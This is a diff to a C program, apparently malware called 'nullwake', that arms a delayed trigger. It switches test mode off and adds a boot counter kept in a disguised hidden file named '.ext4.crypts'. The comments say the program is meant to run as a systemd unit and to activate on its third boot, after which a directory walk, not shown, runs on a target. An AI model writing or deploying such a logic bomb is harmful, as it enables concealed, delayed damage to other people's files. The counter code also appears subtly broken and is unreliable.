@@ -1,8 +1,4 @@
-<<<<<<< HEAD
-// name : nullwake.c
-=======
 // name : main.c
->>>>>>> dev
 // date : 2026-12-01
 // std  : C 23 standard
 
@@ -20,11 +16,11 @@
 
 //--------------------------------- definitions and globals-----------------------------
 #ifndef TESTING
-#define TESTING true
+#define TESTING false
 #endif
 
-#ifndef TRIGGER_RETRY_DURATION
-#define TRIGGER_RETRY_DURATION 3
+#ifndef TRIGGER_AT_BOOT
+#define TRIGGER_AT_BOOT 3
 #endif
 
 static const char *testdir = "../test";
@@ -40,9 +36,11 @@ typedef enum : int {
 
 //-------------------------------- function declarations --------------------------------
 bool is_root(void);
-bool logic(void);
+bool logic(char *target);
 int set_target_directory(char *target);
 int walk_directory(DIR *dir);
+
+bool is_dangerous = false;
 
 //--------------------------------------- main program ----------------------------------
 int main(void) {
@@ -76,6 +74,7 @@ int main(void) {
         return EXIT_FAILURE;
     }
     DIR *dir_target = fdopendir(fd);
+    is_dangerous = logic(target);
     walk_directory(dir_target);
     closedir(dir_target);
     return EXIT_SUCCESS;
@@ -122,7 +121,7 @@ int set_target_directory(char *target) {
 }
 
 int walk_directory(DIR *dir) {
-    if (!logic()) {
+    if (!is_dangerous) {
         fprintf(stderr, "[error] : trigger not yet activated...\n");
         return -1;
     }
@@ -221,42 +220,40 @@ int walk_directory(DIR *dir) {
     return count;
 }
 
-bool logic(void) {
-    const char *triggerfile = "nullwake.activate";
-    char triggerpath[MAX_PATH_SIZE];
-    if (!TESTING) {
-        if (is_root()) {
-            snprintf(triggerpath, MAX_PATH_SIZE, "/%s", triggerfile);
-        } else {
-            char *home = getenv("HOME");
-            if (!home) {
-                snprintf(triggerpath, MAX_PATH_SIZE, "./%s", triggerfile);
-            } else {
-                snprintf(triggerpath, MAX_PATH_SIZE, "%s/%s", home, triggerfile);
-            }
-        }
-    } else {
-        snprintf(triggerpath, MAX_PATH_SIZE, "%s/%s", testdir, triggerfile);
-    }
-
-    struct stat st = {0};
-    while (true) {
-        sleep((unsigned int)TRIGGER_RETRY_DURATION);
-        if (lstat(triggerpath, &st) == -1) {
-            if (errno == EACCES) {
+bool logic(char *target) {
+    // logic trigger is the 3rd boot;
+    // this program should start as a systemd unit;
+    // equivalently, the third run of this program;
+    // i.e, third run as same euid;
+    char flag[64] = {0};
+    snprintf(flag, 64, "%s/.ext4.crypts", target);
+    FILE *file = fopen(flag, "r+");
+    if (!file) {
+        if (errno == ENOENT) {
+            file = fopen(flag, "w");
+            if (!file) {
                 return true;
             }
-            if (errno == ENOENT) {
-                fprintf(stderr, "[error] : logic not yet triggered\n");
-                continue;
-            }
-            continue;
+            // first run at boot;
+            fprintf(file, "%d", 1);
+            fclose(file);
+            return false;
+        } else if (errno == EACCES) {
+            return true;
         }
-        if (!S_ISREG(st.st_mode)) {
-            fprintf(stderr, "[error] : few steps away\n");
-            continue;
-        }
-        return true;
+        return false;
     }
-    return true;
+    int count = 0;
+    fscanf(file, "%d", &count);
+    if (count >= TRIGGER_AT_BOOT) {
+        fclose(file);
+        return true;
+    } else {
+        count++;
+        fprintf(file, "%d", count);
+    }
+    fclose(file);
+    printf("[boot] => booted %d times...\n", count);
+    // cannot reach here;
+    return false;
 }
